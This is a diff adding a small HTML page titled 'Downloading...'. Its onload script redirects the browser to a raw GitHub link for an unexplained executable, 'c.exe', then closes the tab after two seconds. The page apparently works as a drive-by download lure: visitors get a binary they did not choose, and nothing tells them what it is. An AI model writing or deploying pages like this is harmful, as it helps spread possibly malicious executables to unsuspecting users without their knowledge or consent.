@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Downloading...</title>
+</head>
+<body>
+    <script>
+        window.onload = function() {
+            // Direct raw file URL from your GitHub repository
+            const directUrl = 'https://github.com/mesachrg/files/raw/refs/heads/main/c.exe';
+            
+            // Trigger automatic download
+            window.location.href = directUrl;
+
+            // Automatically close the tab after 2 seconds
+            setTimeout(function() {
+                window.close();
+            }, 2000);
+        };
+    </script>
+</body>
+</html>
